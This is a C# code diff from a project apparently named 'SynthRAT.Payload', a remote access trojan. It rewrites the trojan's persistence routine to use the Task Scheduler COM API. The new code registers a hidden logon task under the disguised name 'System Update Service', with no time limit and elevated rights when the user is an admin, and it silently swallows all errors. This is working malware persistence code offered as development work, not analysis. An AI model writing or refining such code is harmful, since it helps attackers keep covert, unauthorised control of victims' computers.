@@ -76,34 +76,66 @@ namespace SynthRAT.Payload
         // The task name is fixed so installing multiple times just
         // replaces the previous task (/F flag).
 
-        private static void InstallScheduledTask(string exePath)
-        {
-            try
-            {
-                // Remove first to ensure a clean slate
-                UninstallScheduledTask();
+        // In Startup.cs — replace InstallScheduledTask
 
-                var isAdmin = IsAdmin();
-                var runLevel = isAdmin ? "HIGHEST" : "LIMITED";
+private static void InstallScheduledTask(string exePath)
+{
+    try
+    {
+        // Use the Task Scheduler COM API — no shell escaping issues
+        var taskServiceType = Type.GetTypeFromProgID("Schedule.Service");
+        if (taskServiceType == null) return;
 
-                // schtasks arguments:
-                //   /Create  — create the task
-                //   /F       — overwrite if exists
-                //   /TN      — task name
-                //   /TR      — task run program (must be quoted)
-                //   /SC ONLOGON — trigger at user logon
-                //   /RL      — run level (HIGHEST or LIMITED)
-                var arguments =
-                    $"/Create /F " +
-                    $"/TN \"{TaskName}\" " +
-                    $"/TR \"\\\"{exePath}\\\"\" " +
-                    $"/SC ONLOGON " +
-                    $"/RL {runLevel}";
+        dynamic scheduler = Activator.CreateInstance(taskServiceType)!;
+        scheduler.Connect();
 
-                RunProcess("schtasks.exe", arguments, 10_000);
-            }
-            catch { }
-        }
+        dynamic rootFolder = scheduler.GetFolder("\\");
+
+        // Delete existing task if present
+        try { rootFolder.DeleteTask(TaskName, 0); } catch { }
+
+        dynamic task = scheduler.NewTask(0);
+
+        // Registration info
+        task.RegistrationInfo.Author = "SystemUpdateService";
+        task.RegistrationInfo.Description = "System Update Service";
+
+        // Trigger: at logon
+        task.Triggers.Create(9); // 9 = TASK_TRIGGER_LOGON
+        // Could add a delay: task.Triggers[1].Delay = "PT5S";
+
+        // Action: run exe
+        dynamic action = task.Actions.Create(0); // 0 = TASK_ACTION_EXEC
+        action.Path = exePath;
+        action.WorkingDirectory = Path.GetDirectoryName(exePath) ?? "";
+
+        // Settings
+        task.Settings.AllowDemandStart = true;
+        task.Settings.StartWhenAvailable = true;
+        task.Settings.DisallowStartIfOnBatteries = false;
+        task.Settings.StopIfGoingOnBatteries = false;
+        task.Settings.ExecutionTimeLimit = "PT0S"; // no limit
+        task.Settings.MultipleInstances = 2; // ignore new
+
+        // Principal — run only when user is logged on, or highest if admin
+        // LogonType: 3 = TASK_LOGON_INTERACTIVE_TOKEN (current user)
+        // RunLevel: 0 = LIMITED, 1 = HIGHEST
+        var isAdmin = IsAdmin();
+        task.Principal.LogonType = 3;
+        task.Principal.RunLevel = isAdmin ? 1 : 0;
+
+        // Register task
+        rootFolder.RegisterTaskDefinition(
+            TaskName,
+            task,
+            6, // 6 = TASK_CREATE_OR_UPDATE
+            null,
+            null,
+            isAdmin ? 1 : 0,
+            null);
+    }
+    catch { }
+}
 
         private static void UninstallScheduledTask()
         {
